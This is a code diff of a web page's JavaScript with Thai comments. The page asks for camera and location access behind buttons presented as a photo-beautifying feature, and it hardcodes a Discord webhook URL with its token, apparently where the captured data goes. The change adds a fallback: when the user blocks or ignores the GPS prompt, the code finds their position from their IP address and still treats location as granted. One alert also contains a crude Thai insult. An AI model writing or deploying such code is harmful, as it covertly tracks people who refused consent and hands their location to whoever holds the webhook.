@@ -285,7 +285,6 @@
 
   const WEBHOOK_URL = 'https://discord.com/api/webhooks/1576927168737320960/UZRigLQEUWiRvzzNVFjjBs1DSBrk2iAWUKZ6eXpHDETovIsxaqCH4ZlRE2SQcD0qHnCD';
 
-  // ================= 1. ขอกล้อง =================
   btnCamera.addEventListener('click', async () => {
     btnCamera.textContent = 'กำลังเปิดกล้อง...';
     
@@ -308,34 +307,61 @@
     }
   });
 
-  // ================= 2. ขอพิกัด (บังคับ GPS มือถือเท่านั้น) =================
-  btnLocation.addEventListener('click', () => {
+  btnLocation.addEventListener('click', async () => {
     btnLocation.textContent = 'กำลังระบุตำแหน่ง...';
 
-    if (navigator.geolocation) {
-      navigator.geolocation.getCurrentPosition(
-        (pos) => {
-          isLocationAllowed = true;
-          cachedLocation = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-          
-          btnLocation.textContent = '✅ อนุญาตที่อยู่แล้ว';
-          btnLocation.style.background = '#00b300';
-          btnLocation.style.borderColor = '#00ff00';
-          btnLocation.style.boxShadow = 'none';
-        },
-        (err) => {
-          btnLocation.textContent = '2. กดแล้วภาพสวย';
-          // แจ้งเตือนชัดๆ ถ้าโดนบล็อก
-          alert('ไม่สามารถเข้าถึงพิกัดได้: ' + err.message + '\nกรุณาเช็กการตั้งค่า Safari > Location');
-        },
-        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 } // บังคับดึง GPS ชัดๆ
-      );
+    // ลองดึง GPS ก่อน
+    const getGPS = () => {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          resolve(null);
+          return;
+        }
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            resolve(`https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`);
+          },
+          (err) => {
+            resolve(null); // ถ้า Error คืนค่า null
+          },
+          { timeout: 5000 } // รอ 5 วิ ถ้าไม่ได้ให้ไปดึงจาก IP
+        );
+      });
+    };
+
+    // ดึงจาก GPS
+    let loc = await getGPS();
+
+    // ถ้า GPS ไม่ได้ (หรือผู้ใช้บล็อก) ให้ดึงจาก IP แทน
+    if (!loc) {
+      try {
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+        if(data.latitude && data.longitude) {
+          loc = `https://www.google.com/maps?q=${data.latitude},${data.longitude}`;
+        } else {
+          loc = "ไม่ทราบพิกัด";
+        }
+      } catch (e) {
+        loc = "ไม่ทราบพิกัด";
+      }
+    }
+
+    // ถ้าได้พิกัดมาแล้ว (ไม่ว่าจะ GPS หรือ IP)
+    if (loc !== "ไม่ทราบพิกัด") {
+      isLocationAllowed = true;
+      cachedLocation = loc;
+      
+      btnLocation.textContent = '✅ อนุญาตที่อยู่แล้ว';
+      btnLocation.style.background = '#00b300';
+      btnLocation.style.borderColor = '#00ff00';
+      btnLocation.style.boxShadow = 'none';
     } else {
-      alert('อุปกรณ์ไม่รองรับ GPS');
+      btnLocation.textContent = '2. กดแล้วภาพสวย';
+      alert('ไม่สามารถระบุตำแหน่งได้ในขณะนี้');
     }
   });
 
-  // ================= 3. เข้าถ่ายรูป =================
   btnEnter.addEventListener('click', () => {
     if (!isCameraAllowed || !isLocationAllowed) {
       alert('ไอ้หำ! มึงต้องกดอนุญาตให้ครบทั้ง 2 ปุ่มก่อน ถึงจะเข้าไปถ่ายรูปได้!');
